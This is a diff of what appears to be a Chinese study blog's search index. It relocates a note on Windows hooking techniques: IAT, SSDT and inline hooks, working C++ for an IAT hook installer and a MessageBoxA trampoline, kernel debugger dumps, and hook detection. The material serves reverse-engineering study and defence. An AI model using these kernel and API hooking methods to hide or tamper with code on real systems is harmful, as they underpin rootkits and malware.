-0: kd&gt; dd nt!pIofCompleteRequest83fa5a60  83eb3809 83ec0eed 83ecf3a5 0000000383fa5a70  86545000 86546000 00000120 ffffffff83fa5a80  00000001 00000000 00000002 0000000083fa5a90  00000004 00000000 00000008 0000000083fa5aa0  00000000 00000000 00000000 0000000083fa5ab0  00000000 00000000 00000000 0000000083fa5ac0  00000000 00000000 00000000 0000000083fa5ad0  00000000 00000000 00000000 00000000
-
-0: kd&gt; uu 83eb3809nt!IopfCompleteRequest:83eb3809 8bff            mov     edi,edi83eb380b 55              push    ebp83eb380c 8bec            mov     ebp,esp83eb380e 83e4f8          and     esp,0FFFFFFF8h83eb3811 83ec24          sub     esp,24h83eb3814 53              push    ebx83eb3815 56              push    esi83eb3816 8bf1            mov     esi,ecx
-
-这些函数都与IRP处理有关。
-Inline Hook直接修改指令的Hook。
-一般有5种模式。
-jmp xxxxxxxx(5字节)直接跳转xxxxxxxx。
-E9 xx xx xx xx
-
-push xxxxxxxx&#x2F;ret(6字节)通过压栈返回实现跳转到xxxxxxxx。
-68 xx xx xx xxc3
-
-mov eax,xxxxxxx&#x2F;jmp eax(7字节)B8 xx xx xx 00FF E0
-
-call Hook(更换指令或输入表)类似Address Hook只不过是直接修改CPU中的指令call指向的函数地址。
-如：
-e8 09 00 00 00
-
-Hook为：
-e8 10 00 00 00
-
-HotPatch Hook一个短跳加一个长跳(7个字节)。
-如：
-9090 909090908b ff;入口地址
-
-改为：
-e9 66 08 66 89eb f9;入口地址，跳转到上一条长跳
-
-可以通用hook不管有没有SEH的api入口。
-基于异常处理的Hook其实就是修改SEH或者VEH链中存放SEH或者VEH处理函数的地址。
-一些不是Hook的HookPE文件被感染，导致OEP被修改系统回调机制和分层模型
-各种回调机制；
-
-如消息钩子以及内核中各种回调。
-
-分层服务和过滤驱动模型；
-
-如LSP服务提供者以及驱动模型（Class&#x2F;Port&#x2F;MiniPort）。
-Hook位置的挑选从用户程序到端口驱动，越往下Hook得到的控制权就越晚，也越难被绕过。应用层上，对API Hook就已经够用了；内核中，一般Hook SSDT和SSDT Shaodow以及用于切换ring0 ring3的KiFastCallEntry比较方便。
-Hook的典型过程Inline Hook以及Address Hook都需要定义一个Detour函数替代被Hook的函数，其原型，调用约定以及返回值都需要与原函数一样。以MessageBoxA为例，自定义Detour函数如下：
-int WINAPI My_MessageBoxA(   HWMD hWnd,   LPCTSTR lpText,   LPCTSTR lpCaption,   UINT uType);
-
-这里使用WINAPI来显示定义Detour函数与被Hook函数调用约定一样，为__stdcall，否则在VC++默认编译时，对函数默认调用约定为__cdecl。
-如果在Detour函数中调用原函数来实现功能，就需要某种方式调用原函数，这里Address Hook与Inline Hook方式是不一样的。
-Address Hook实施过程处理定义Detour函数，还需要定义一个与被Hook函数原型一致的函数指针，指向原始函数：
-typedef int (WINAPI* POI_MessageBoxA)(	HWND hWnd,	LPCTSTR lpText,	LPCTSTR lpCaption,	UINT uType 	);POI_MessageBoxA oldMessageBox = NULL;
-
-然后查表替换原地址，关闭写保护，以及写入Detour函数地址。
-IAT HookBOOL InstallModuleIATHook(	HMODULE hModToHook,	char* szModuleName,	char* szFuncName,	PVOID DetourFunc,	PULONG* pThunkPointer,	ULONG* pOriginalFuncAddr)&#123;	PIMAGE_IMPORT_DESCRIPTOR pImportDescriptor;	PIMAGE_THUNK_DATA pThunkData;	ULONG ulSize;	HMODULE hModule = 0;	ULONG TargetFunAddr;	PULONG lpAddr;	char* szModName;	BOOL result = FALSE;	BOOL bRetn	= FALSE;	//获取目标函数地址	hModule = LoadLibrary(szModuleName);	TargetFunAddr = (ULONG)GetProcAddress(hModule, szFuncName);	//获取待Hook模块输入表的起始地址	pImportDescriptor = (PIMAGE_IMPORT_DESCRIPTOR)ImageDirectoryEntryToData(hModToHook,TRUE,IMAGE_DIRECTORY_ENTRY_IMPORT,&amp;ulSize);	while (pImportDescriptor-&gt;FirstThunk)//FirstThunk里存储的就是IAT的RVA	&#123;		szModName = (char*)((PBYTE)hModToHook+pImportDescriptor-&gt;Name);//找到需要Hook的模块		cout &lt;&lt; &quot;当前模块名称：&quot; &lt;&lt; szModName &lt;&lt; endl;		if (stricmp(szModName, szModuleName)!= 0) &#123;			cout &lt;&lt; &quot;不是需求匹配的模块！&quot; &lt;&lt; endl;			pImportDescriptor++;			continue;		&#125;		pThunkData = (PIMAGE_THUNK_DATA)((BYTE*)hModToHook + pImportDescriptor-&gt;FirstThunk);		while (pThunkData-&gt;u1.Function)		&#123;			lpAddr = (ULONG*)pThunkData;			if ((*lpAddr) == TargetFunAddr)			&#123;				cout &lt;&lt; &quot;找到目标地址！&quot; &lt;&lt; endl;				//修改输入表内存页为可写				DWORD dwOldProtect;				MEMORY_BASIC_INFORMATION mbi;//存放虚拟页				VirtualQuery(lpAddr, &amp;mbi, sizeof(mbi));//找到目标虚拟页				bRetn = VirtualProtect(mbi.BaseAddress, mbi.RegionSize, PAGE_EXECUTE_READWRITE, &amp;dwOldProtect);//将虚拟页修改为可wrx				if (bRetn) &#123;					if (pThunkData != NULL) &#123;//修改成功						*pThunkPointer = lpAddr;					&#125;					if (pOriginalFuncAddr != NULL) &#123;						*pOriginalFuncAddr = *lpAddr;					&#125;					*lpAddr = (ULONG)DetourFunc;//修改地址					result = TRUE;					//恢复内存地址					VirtualProtect(mbi.BaseAddress, mbi.RegionSize, dwOldProtect, 0);					cout &lt;&lt; &quot;目标函数：&quot; &lt;&lt; szFuncName &lt;&lt; &quot;地址被Hook为&quot; &lt;&lt; DetourFunc &lt;&lt;&quot;。&quot;&lt;&lt; endl;									&#125;				break;			&#125;			pThunkData++;		&#125;		pImportDescriptor++;	&#125;	FreeLibrary(hModule);	oldMessageBox = (POI_MessageBoxA)pOriginalFuncAddr;	return result;&#125;
-
-实验结果：
-
-
-虚函数Hook几个注意点：
-
-确定目标函数在目标雷中的位置以及函数原型；
-定义DetourClass和TrampolineClass；
-修改虚函数表实现Hook；
-
-SSDT Hook
-定义Detour函数以及一个函数指针；
-通过硬编码方式检索系统版本，找出SSDT索引；
-去掉虚拟页写保护，这里可以通过清楚CPU控制寄存器cr0；
-安装Hook；
-
-Inline Hook实施过程几个概念：
-
-TargetFun：用被Hook的目标函数；
-DetourFun：用于替代TargrtFun的自定义函数；
-TrampolineFun：调用函数的入口。在该函数中要执行的TargetFun中被替换的前几条指令；
-
-具体过程这里针对MessageBoxA进行实验。
-
-确定Hook方式以及在TrampolineFun中使用的指令；
-
-可以观察到MessageBoxA函数开头如下：
-763E13D0    8BFF            mov edi,edi763E13D2    55              push ebp763E13D3    8BEC            mov ebp,esp
-
-正好是5个字节，使用长跳的机器码进行Inline Hook，即将这几个字节修改为如下形式：
-E9 xx xx xx xx
-
-当Detour函数执行完毕，需要使用TrampolineFun调用这三条指令来正常调用原函数：
-mov edi,edipush ebpmov ebp,esp
-
-
-设置TrampolineFun函数；
-
-PBYTE AddrMessageBoxA = (PBYTE)GetProcAddress(GetModuleHandle(&quot;user32.dll&quot;), &quot;MessageBoxA&quot;);//TrampolineFun，保存原函数正常执行__declspec(naked)int WINAPI OriginalMessageBox(HWND hWnd, LPCTSTR lpText, LPCTSTR lpCaption, UINT uType)&#123;	_asm &#123;		mov edi,edi		push ebp		mov ebp,esp		jmp g_JmpBackAddr	&#125;&#125;
-
-
-将jmp指令写入，并设置TrampolineFun即可；
-
-这里为了方便显示Hook的结果，写了个小程序：
-#include&quot;windows.h&quot;#include&lt;iostream&gt;using std::cout;using std::endl;using std::cin;void show_msg();void show_several_bytes();void show_byte(ULONG addr, int length = 1);int main() &#123;	while (1) &#123;		cout &lt;&lt; &quot;TEST YOUR HOOK&quot; &lt;&lt; endl;		cout &lt;&lt; &quot;1.show messagebox;&quot; &lt;&lt; endl;		cout &lt;&lt; &quot;2.show several bytes of the api;&quot; &lt;&lt; endl;		cout &lt;&lt; &quot;input the index:&quot; &lt;&lt; endl;		char input;		cin &gt;&gt; input;		if (input == &#x27;1&#x27;) &#123;			show_msg();		&#125;		else if (input == &#x27;2&#x27;) &#123;			show_several_bytes();		&#125;		else &#123;			cout &lt;&lt; &quot;WRONG INPUT!\n&quot;;		&#125;		cout &lt;&lt; endl;	&#125;&#125;void show_msg() &#123;	MessageBox(NULL, &quot;pop-ups&quot;, &quot;pop-ups&quot;, MB_OK);&#125;void show_several_bytes() &#123;	HMODULE user32_mod = GetModuleHandle(&quot;user32.dll&quot;);	ULONG msgbox_addr = (ULONG)GetProcAddress(user32_mod, &quot;MessageBoxA&quot;);	show_byte(msgbox_addr, 5);&#125;void show_byte(ULONG addr, int length) &#123;	printf(&quot;0x%p 开始的 %d 个字节：&quot;, addr, length);	for (int i = 0; i &lt; length; i++) &#123;		BYTE t;		__asm &#123;			mov		eax, addr			mov		al, byte ptr[eax]			mov		t, al		&#125;		printf(&quot;%x &quot;, t);		addr = addr + 1;	&#125;	cout &lt;&lt; endl;&#125;
-
-测试结果（这里由于没有对源代码的一部分进行修改导致了地址的错误，这里就演示一下字节的修改）：
-Hook前：
-
-Hook后：
-
-
-tips
-使用ReadProcessMemory以及WriteProcessMemory函数可以方便的读写内存；
-方便的显示指定地址字节的内容的函数设计：
-
-void show_byte(ULONG addr, int length) &#123;	printf(&quot;0x%p 开始的 %d 个字节：&quot;, addr, length);	for (int i = 0; i &lt; length; i++) &#123;		BYTE t;		__asm &#123;			mov		eax, addr			mov		al, byte ptr[eax]			mov		t, al		&#125;		printf(&quot;%x &quot;, t);		addr = addr + 1;	&#125;	cout &lt;&lt; endl;&#125;
-
-Hook的检测Address Hook检测寻找原始的Address,与当前Address进行对比。 
-
-IAT Hook：加载待检测的PE模块，然后对IAT进行对比。
-SSDT Hook，Shadow SSDT Hook：将内核文件加载，手动计算实际地址，然后进行对比。
-一些无法获取确切地址的Hook，检测Address是否再这个驱动模块的地址范围。
-
-Inline Hook检测步骤如下：
-
-加载待检测的PE映像，根据实际地址进行重定位。
-对代码所在的节进行检查和比对。
-
-]]></content>
-      <categories>
-        <category>《加密与解密》笔记</category>
-      </categories>
-      <tags>
-        <tag>笔记</tag>
-        <tag>逆向</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>note20200903</title>
     <url>/2023/10/16/note20200903/</url>
     <content><![CDATA[专用加密软件壳压缩壳
@@ -13978,6 +13788,196 @@ f2重新载入DLL文件，下内存访问断点在.rdata段，这样中断以后
 
 Fix Dump使用刚才LordPE dump的文件即可。
 构造重定位表这里可以直接使用书中给的ReloREC.exe程序添加重定位表，这里实际测试以后会出现错误：
+
+]]></content>
+      <categories>
+        <category>《加密与解密》笔记</category>
+      </categories>
+      <tags>
+        <tag>笔记</tag>
+        <tag>逆向</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>note20200821</title>
+    <url>/2023/10/16/note20200821/</url>
+    <content><![CDATA[Hook的分类Address Hook即修改某些函数的地址，他们可能存放在某个函数表中，可能是存在例程中，可能是在MSR寄存器中，也可能是某个特点函数指针。
+
+
+各类表中的地址
+PE的IAT
+
+仅针对某个PE的模块的IAT进行Hook，想要对加载的所有模块起作用就必须变量进程内模块，对目标API进行Hook。
+
+PE的EAT
+
+EAT存放的是函数地址的偏移，所以想要使用针对EAT的Hook，就需要计算目标函数与修改后函数地址的偏。该方式的Hook进行后，所有试图通过输入表获取函数地址的行为都会收到影响。
+
+user32.dll的回调函数表
+
+user32.dll中的UER32!apfnDispatch的回调函数表存放了各种用于GUI的回调函数，当修改了这里的函数地址后，就可以进行Hook。
+
+IDT
+
+IDT即系统中断ID，IDT的基址存放在idtr寄存器中，表内项目数存放在idtl寄存器中，每个中断项的中断处理例程成为ISR。
+
+SSDT以及Shadow SSDT
+
+SSDT表即系统服务描述符表，在API调用系统服务处理时使用。Shadow SSDT表用于处理各种GUI服务。
+
+C++类的虚函数表
+
+即类中第一个地址，该地址为虚函数表的地址。
+
+COM接口的功能函数表
+
+COM接口函数都放在一个函数中，与虚函数表类似。
+处理例程地址
+DRIVER_OBJECT的MajorFunction及FastIo派遣例程地址。
+
+windows 7 x86调试结果：
+ntfs的DRIVER_OBJECT：
+2: kd&gt; !drvobj ntfsDriver object (86e1c660) is for: \FileSystem\NtfsDriver Extension List: (id , addr)Device Object list:8789c020  8723b638  2: kd&gt; dt _DRIVER_OBJECT 86e1c660nt!_DRIVER_OBJECT   +0x000 Type             : 0n4   +0x002 Size             : 0n168   +0x004 DeviceObject     : 0x8789c020 _DEVICE_OBJECT   +0x008 Flags            : 0x92   +0x00c DriverStart      : 0x890b0000 Void   +0x010 DriverSize       : 0x12f000   +0x014 DriverSection    : 0x8633b2b8 Void   +0x018 DriverExtension  : 0x86e1c708 _DRIVER_EXTENSION   +0x01c DriverName       : _UNICODE_STRING &quot;\FileSystem\Ntfs&quot;   +0x024 HardwareDatabase : 0x841b3250 _UNICODE_STRING &quot;\REGISTRY\MACHINE\HARDWARE\DESCRIPTION\SYSTEM&quot;   +0x028 FastIoDispatch   : 0x890ef900 _FAST_IO_DISPATCH   +0x02c DriverInit       : 0x891b39fa     long  Ntfs!GsDriverEntry+0   +0x030 DriverStartIo    : (null)    +0x034 DriverUnload     : (null)    +0x038 MajorFunction    : [28] 0x8915a832     long  Ntfs!NtfsFsdCreate+0
+
+MajorFunction函数表：
+2: kd&gt; dds 0x86e1c660+0x3886e1c698  8915a832 Ntfs!NtfsFsdCreate86e1c69c  83efcda3 nt!IopInvalidDeviceRequest86e1c6a0  8915b3d3 Ntfs!NtfsFsdClose86e1c6a4  890c3a7e Ntfs!NtfsFsdRead86e1c6a8  890c4599 Ntfs!NtfsFsdWrite86e1c6ac  891557af Ntfs!NtfsFsdDispatchWait86e1c6b0  890be078 Ntfs!NtfsFsdSetInformation86e1c6b4  891557af Ntfs!NtfsFsdDispatchWait86e1c6b8  891557af Ntfs!NtfsFsdDispatchWait86e1c6bc  8912fc7b Ntfs!NtfsFsdFlushBuffers86e1c6c0  8915600e Ntfs!NtfsFsdDispatch86e1c6c4  8915600e Ntfs!NtfsFsdDispatch86e1c6c8  8915ed28 Ntfs!NtfsFsdDirectoryControl86e1c6cc  89146244 Ntfs!NtfsFsdFileSystemControl86e1c6d0  8914fefd Ntfs!NtfsFsdDeviceControl86e1c6d4  83efcda3 nt!IopInvalidDeviceRequest86e1c6d8  89190847 Ntfs!NtfsFsdShutdown86e1c6dc  890cd49d Ntfs!NtfsFsdLockControl86e1c6e0  8915bc9e Ntfs!NtfsFsdCleanup86e1c6e4  83efcda3 nt!IopInvalidDeviceRequest86e1c6e8  8915600e Ntfs!NtfsFsdDispatch86e1c6ec  8915600e Ntfs!NtfsFsdDispatch86e1c6f0  83efcda3 nt!IopInvalidDeviceRequest86e1c6f4  83efcda3 nt!IopInvalidDeviceRequest86e1c6f8  83efcda3 nt!IopInvalidDeviceRequest86e1c6fc  891557af Ntfs!NtfsFsdDispatchWait86e1c700  891557af Ntfs!NtfsFsdDispatchWait86e1c704  89120517 Ntfs!NtfsFsdPnp86e1c708  86e1c66086e1c70c  0000000086e1c710  0000000186e1c714  000a0008
+
+FastIo函数表：
+2: kd&gt; dds 0x86e1c660+0x2886e1c688  890ef900 Ntfs!NtfsFastIoDispatch86e1c68c  891b39fa Ntfs!GsDriverEntry86e1c690  0000000086e1c694  0000000086e1c698  8915a832 Ntfs!NtfsFsdCreate86e1c69c  83efcda3 nt!IopInvalidDeviceRequest86e1c6a0  8915b3d3 Ntfs!NtfsFsdClose86e1c6a4  890c3a7e Ntfs!NtfsFsdRead86e1c6a8  890c4599 Ntfs!NtfsFsdWrite86e1c6ac  891557af Ntfs!NtfsFsdDispatchWait86e1c6b0  890be078 Ntfs!NtfsFsdSetInformation86e1c6b4  891557af Ntfs!NtfsFsdDispatchWait86e1c6b8  891557af Ntfs!NtfsFsdDispatchWait86e1c6bc  8912fc7b Ntfs!NtfsFsdFlushBuffers86e1c6c0  8915600e Ntfs!NtfsFsdDispatch86e1c6c4  8915600e Ntfs!NtfsFsdDispatch86e1c6c8  8915ed28 Ntfs!NtfsFsdDirectoryControl86e1c6cc  89146244 Ntfs!NtfsFsdFileSystemControl86e1c6d0  8914fefd Ntfs!NtfsFsdDeviceControl86e1c6d4  83efcda3 nt!IopInvalidDeviceRequest86e1c6d8  89190847 Ntfs!NtfsFsdShutdown86e1c6dc  890cd49d Ntfs!NtfsFsdLockControl86e1c6e0  8915bc9e Ntfs!NtfsFsdCleanup86e1c6e4  83efcda3 nt!IopInvalidDeviceRequest86e1c6e8  8915600e Ntfs!NtfsFsdDispatch86e1c6ec  8915600e Ntfs!NtfsFsdDispatch86e1c6f0  83efcda3 nt!IopInvalidDeviceRequest86e1c6f4  83efcda3 nt!IopInvalidDeviceRequest86e1c6f8  83efcda3 nt!IopInvalidDeviceRequest86e1c6fc  891557af Ntfs!NtfsFsdDispatchWait86e1c700  891557af Ntfs!NtfsFsdDispatchWait86e1c704  89120517 Ntfs!NtfsFsdPnp
+
+
+StartIo等特殊例程的地址。
+
+StartIo在atapi对象中：
+2: kd&gt; !drvobj atapiDriver object (874c6840) is for: \Driver\atapiDriver Extension List: (id , addr)(88db2006 86d89418)  Device Object list:874bb030  8749e028  87495028  8748c02887483028  8747a028  87471028  8746802887461028  87455028  8744c028  874430288743a028  87431028  87428028  8741f02887416028  8740d028  87404028  873fb028873f2028  873e9028  873e0028  873d7028873ce028  873c5028  873bc028  873b3028873aa028  873a3028  8739c028  863da028863de028  2: kd&gt; dt _DRIVER_OBJECT 874c6840nt!_DRIVER_OBJECT   +0x000 Type             : 0n4   +0x002 Size             : 0n168   +0x004 DeviceObject     : 0x874bb030 _DEVICE_OBJECT   +0x008 Flags            : 0x12   +0x00c DriverStart      : 0x88e13000 Void   +0x010 DriverSize       : 0x9000   +0x014 DriverSection    : 0x8633b6b0 Void   +0x018 DriverExtension  : 0x874c68e8 _DRIVER_EXTENSION   +0x01c DriverName       : _UNICODE_STRING &quot;\Driver\atapi&quot;   +0x024 HardwareDatabase : 0x841b3250 _UNICODE_STRING &quot;\REGISTRY\MACHINE\HARDWARE\DESCRIPTION\SYSTEM&quot;   +0x028 FastIoDispatch   : (null)    +0x02c DriverInit       : 0x88e1903e     long  atapi!GsDriverEntry+0   +0x030 DriverStartIo    : (null)    +0x034 DriverUnload     : 0x88daade6     void  ataport!IdePortUnload+0   +0x038 MajorFunction    : [28] 0x88daf8cc     long  ataport!PortWdmAlwaysStatusSuccessIrp+0
+
+
+OBJECT_TYPE中_OBJECT_TYOE_INITIALIZER包含的各种处理过程。
+
+特殊基础器中的地址Windows使用MSR寄存器组中的IA32_SYSNTER_EIP的值作为内核调用的入口，当在ntdll中调用汇编指令sysenter进入内核时，CPU会首先执行到这里。可以修改MSR寄存器中保存的快速调用入口函数地址。
+0: kd&gt; rdmsr 0x176msr[176] = 00000000`83e790c00: kd&gt; u 83e790c0nt!KiFastCallEntry:83e790c0 b923000000      mov     ecx,23h83e790c5 6a30            push    30h83e790c7 0fa1            pop     fs83e790c9 8ed9            mov     ds,cx83e790cb 8ec1            mov     es,cx83e790cd 648b0d40000000  mov     ecx,dword ptr fs:[40h]83e790d4 8b6104          mov     esp,dword ptr [ecx+4]83e790d7 6a23            push    23h
+
+特定的函数指针特定的函数指针存放在一个已知的地址中，如nt!IoCompleteRequest：
+0: kd&gt; u nt!IoCompleteRequestnt!IoCompleteRequest:83f14401 8bff            mov     edi,edi83f14403 55              push    ebp83f14404 8bec            mov     ebp,esp83f14406 8a550c          mov     dl,byte ptr [ebp+0Ch]83f14409 8b4d08          mov     ecx,dword ptr [ebp+8]83f1440c ff15605afa83    call    dword ptr [nt!pIofCompleteRequest (83fa5a60)];函数存在指针中83f14412 5d              pop     ebp83f14413 c20800          ret     8
+
+0: kd&gt; dd nt!pIofCompleteRequest83fa5a60  83eb3809 83ec0eed 83ecf3a5 0000000383fa5a70  86545000 86546000 00000120 ffffffff83fa5a80  00000001 00000000 00000002 0000000083fa5a90  00000004 00000000 00000008 0000000083fa5aa0  00000000 00000000 00000000 0000000083fa5ab0  00000000 00000000 00000000 0000000083fa5ac0  00000000 00000000 00000000 0000000083fa5ad0  00000000 00000000 00000000 00000000
+
+0: kd&gt; uu 83eb3809nt!IopfCompleteRequest:83eb3809 8bff            mov     edi,edi83eb380b 55              push    ebp83eb380c 8bec            mov     ebp,esp83eb380e 83e4f8          and     esp,0FFFFFFF8h83eb3811 83ec24          sub     esp,24h83eb3814 53              push    ebx83eb3815 56              push    esi83eb3816 8bf1            mov     esi,ecx
+
+这些函数都与IRP处理有关。
+Inline Hook直接修改指令的Hook。
+一般有5种模式。
+jmp xxxxxxxx(5字节)直接跳转xxxxxxxx。
+E9 xx xx xx xx
+
+push xxxxxxxx&#x2F;ret(6字节)通过压栈返回实现跳转到xxxxxxxx。
+68 xx xx xx xxc3
+
+mov eax,xxxxxxx&#x2F;jmp eax(7字节)B8 xx xx xx 00FF E0
+
+call Hook(更换指令或输入表)类似Address Hook只不过是直接修改CPU中的指令call指向的函数地址。
+如：
+e8 09 00 00 00
+
+Hook为：
+e8 10 00 00 00
+
+HotPatch Hook一个短跳加一个长跳(7个字节)。
+如：
+9090 909090908b ff;入口地址
+
+改为：
+e9 66 08 66 89eb f9;入口地址，跳转到上一条长跳
+
+可以通用hook不管有没有SEH的api入口。
+基于异常处理的Hook其实就是修改SEH或者VEH链中存放SEH或者VEH处理函数的地址。
+一些不是Hook的HookPE文件被感染，导致OEP被修改系统回调机制和分层模型
+各种回调机制；
+
+如消息钩子以及内核中各种回调。
+
+分层服务和过滤驱动模型；
+
+如LSP服务提供者以及驱动模型（Class&#x2F;Port&#x2F;MiniPort）。
+Hook位置的挑选从用户程序到端口驱动，越往下Hook得到的控制权就越晚，也越难被绕过。应用层上，对API Hook就已经够用了；内核中，一般Hook SSDT和SSDT Shaodow以及用于切换ring0 ring3的KiFastCallEntry比较方便。
+Hook的典型过程Inline Hook以及Address Hook都需要定义一个Detour函数替代被Hook的函数，其原型，调用约定以及返回值都需要与原函数一样。以MessageBoxA为例，自定义Detour函数如下：
+int WINAPI My_MessageBoxA(   HWMD hWnd,   LPCTSTR lpText,   LPCTSTR lpCaption,   UINT uType);
+
+这里使用WINAPI来显示定义Detour函数与被Hook函数调用约定一样，为__stdcall，否则在VC++默认编译时，对函数默认调用约定为__cdecl。
+如果在Detour函数中调用原函数来实现功能，就需要某种方式调用原函数，这里Address Hook与Inline Hook方式是不一样的。
+Address Hook实施过程处理定义Detour函数，还需要定义一个与被Hook函数原型一致的函数指针，指向原始函数：
+typedef int (WINAPI* POI_MessageBoxA)(	HWND hWnd,	LPCTSTR lpText,	LPCTSTR lpCaption,	UINT uType 	);POI_MessageBoxA oldMessageBox = NULL;
+
+然后查表替换原地址，关闭写保护，以及写入Detour函数地址。
+IAT HookBOOL InstallModuleIATHook(	HMODULE hModToHook,	char* szModuleName,	char* szFuncName,	PVOID DetourFunc,	PULONG* pThunkPointer,	ULONG* pOriginalFuncAddr)&#123;	PIMAGE_IMPORT_DESCRIPTOR pImportDescriptor;	PIMAGE_THUNK_DATA pThunkData;	ULONG ulSize;	HMODULE hModule = 0;	ULONG TargetFunAddr;	PULONG lpAddr;	char* szModName;	BOOL result = FALSE;	BOOL bRetn	= FALSE;	//获取目标函数地址	hModule = LoadLibrary(szModuleName);	TargetFunAddr = (ULONG)GetProcAddress(hModule, szFuncName);	//获取待Hook模块输入表的起始地址	pImportDescriptor = (PIMAGE_IMPORT_DESCRIPTOR)ImageDirectoryEntryToData(hModToHook,TRUE,IMAGE_DIRECTORY_ENTRY_IMPORT,&amp;ulSize);	while (pImportDescriptor-&gt;FirstThunk)//FirstThunk里存储的就是IAT的RVA	&#123;		szModName = (char*)((PBYTE)hModToHook+pImportDescriptor-&gt;Name);//找到需要Hook的模块		cout &lt;&lt; &quot;当前模块名称：&quot; &lt;&lt; szModName &lt;&lt; endl;		if (stricmp(szModName, szModuleName)!= 0) &#123;			cout &lt;&lt; &quot;不是需求匹配的模块！&quot; &lt;&lt; endl;			pImportDescriptor++;			continue;		&#125;		pThunkData = (PIMAGE_THUNK_DATA)((BYTE*)hModToHook + pImportDescriptor-&gt;FirstThunk);		while (pThunkData-&gt;u1.Function)		&#123;			lpAddr = (ULONG*)pThunkData;			if ((*lpAddr) == TargetFunAddr)			&#123;				cout &lt;&lt; &quot;找到目标地址！&quot; &lt;&lt; endl;				//修改输入表内存页为可写				DWORD dwOldProtect;				MEMORY_BASIC_INFORMATION mbi;//存放虚拟页				VirtualQuery(lpAddr, &amp;mbi, sizeof(mbi));//找到目标虚拟页				bRetn = VirtualProtect(mbi.BaseAddress, mbi.RegionSize, PAGE_EXECUTE_READWRITE, &amp;dwOldProtect);//将虚拟页修改为可wrx				if (bRetn) &#123;					if (pThunkData != NULL) &#123;//修改成功						*pThunkPointer = lpAddr;					&#125;					if (pOriginalFuncAddr != NULL) &#123;						*pOriginalFuncAddr = *lpAddr;					&#125;					*lpAddr = (ULONG)DetourFunc;//修改地址					result = TRUE;					//恢复内存地址					VirtualProtect(mbi.BaseAddress, mbi.RegionSize, dwOldProtect, 0);					cout &lt;&lt; &quot;目标函数：&quot; &lt;&lt; szFuncName &lt;&lt; &quot;地址被Hook为&quot; &lt;&lt; DetourFunc &lt;&lt;&quot;。&quot;&lt;&lt; endl;									&#125;				break;			&#125;			pThunkData++;		&#125;		pImportDescriptor++;	&#125;	FreeLibrary(hModule);	oldMessageBox = (POI_MessageBoxA)pOriginalFuncAddr;	return result;&#125;
+
+实验结果：
+
+
+虚函数Hook几个注意点：
+
+确定目标函数在目标雷中的位置以及函数原型；
+定义DetourClass和TrampolineClass；
+修改虚函数表实现Hook；
+
+SSDT Hook
+定义Detour函数以及一个函数指针；
+通过硬编码方式检索系统版本，找出SSDT索引；
+去掉虚拟页写保护，这里可以通过清楚CPU控制寄存器cr0；
+安装Hook；
+
+Inline Hook实施过程几个概念：
+
+TargetFun：用被Hook的目标函数；
+DetourFun：用于替代TargrtFun的自定义函数；
+TrampolineFun：调用函数的入口。在该函数中要执行的TargetFun中被替换的前几条指令；
+
+具体过程这里针对MessageBoxA进行实验。
+
+确定Hook方式以及在TrampolineFun中使用的指令；
+
+可以观察到MessageBoxA函数开头如下：
+763E13D0    8BFF            mov edi,edi763E13D2    55              push ebp763E13D3    8BEC            mov ebp,esp
+
+正好是5个字节，使用长跳的机器码进行Inline Hook，即将这几个字节修改为如下形式：
+E9 xx xx xx xx
+
+当Detour函数执行完毕，需要使用TrampolineFun调用这三条指令来正常调用原函数：
+mov edi,edipush ebpmov ebp,esp
+
+
+设置TrampolineFun函数；
+
+PBYTE AddrMessageBoxA = (PBYTE)GetProcAddress(GetModuleHandle(&quot;user32.dll&quot;), &quot;MessageBoxA&quot;);//TrampolineFun，保存原函数正常执行__declspec(naked)int WINAPI OriginalMessageBox(HWND hWnd, LPCTSTR lpText, LPCTSTR lpCaption, UINT uType)&#123;	_asm &#123;		mov edi,edi		push ebp		mov ebp,esp		jmp g_JmpBackAddr	&#125;&#125;
+
+
+将jmp指令写入，并设置TrampolineFun即可；
+
+这里为了方便显示Hook的结果，写了个小程序：
+#include&quot;windows.h&quot;#include&lt;iostream&gt;using std::cout;using std::endl;using std::cin;void show_msg();void show_several_bytes();void show_byte(ULONG addr, int length = 1);int main() &#123;	while (1) &#123;		cout &lt;&lt; &quot;TEST YOUR HOOK&quot; &lt;&lt; endl;		cout &lt;&lt; &quot;1.show messagebox;&quot; &lt;&lt; endl;		cout &lt;&lt; &quot;2.show several bytes of the api;&quot; &lt;&lt; endl;		cout &lt;&lt; &quot;input the index:&quot; &lt;&lt; endl;		char input;		cin &gt;&gt; input;		if (input == &#x27;1&#x27;) &#123;			show_msg();		&#125;		else if (input == &#x27;2&#x27;) &#123;			show_several_bytes();		&#125;		else &#123;			cout &lt;&lt; &quot;WRONG INPUT!\n&quot;;		&#125;		cout &lt;&lt; endl;	&#125;&#125;void show_msg() &#123;	MessageBox(NULL, &quot;pop-ups&quot;, &quot;pop-ups&quot;, MB_OK);&#125;void show_several_bytes() &#123;	HMODULE user32_mod = GetModuleHandle(&quot;user32.dll&quot;);	ULONG msgbox_addr = (ULONG)GetProcAddress(user32_mod, &quot;MessageBoxA&quot;);	show_byte(msgbox_addr, 5);&#125;void show_byte(ULONG addr, int length) &#123;	printf(&quot;0x%p 开始的 %d 个字节：&quot;, addr, length);	for (int i = 0; i &lt; length; i++) &#123;		BYTE t;		__asm &#123;			mov		eax, addr			mov		al, byte ptr[eax]			mov		t, al		&#125;		printf(&quot;%x &quot;, t);		addr = addr + 1;	&#125;	cout &lt;&lt; endl;&#125;
+
+测试结果（这里由于没有对源代码的一部分进行修改导致了地址的错误，这里就演示一下字节的修改）：
+Hook前：
+
+Hook后：
+
+
+tips
+使用ReadProcessMemory以及WriteProcessMemory函数可以方便的读写内存；
+方便的显示指定地址字节的内容的函数设计：
+
+void show_byte(ULONG addr, int length) &#123;	printf(&quot;0x%p 开始的 %d 个字节：&quot;, addr, length);	for (int i = 0; i &lt; length; i++) &#123;		BYTE t;		__asm &#123;			mov		eax, addr			mov		al, byte ptr[eax]			mov		t, al		&#125;		printf(&quot;%x &quot;, t);		addr = addr + 1;	&#125;	cout &lt;&lt; endl;&#125;
+
+Hook的检测Address Hook检测寻找原始的Address,与当前Address进行对比。 
+
+IAT Hook：加载待检测的PE模块，然后对IAT进行对比。
+SSDT Hook，Shadow SSDT Hook：将内核文件加载，手动计算实际地址，然后进行对比。
+一些无法获取确切地址的Hook，检测Address是否再这个驱动模块的地址范围。
+
+Inline Hook检测步骤如下：
+
+加载待检测的PE映像，根据实际地址进行重定位。
+对代码所在的节进行检查和比对。
 
 ]]></content>
       <categories>
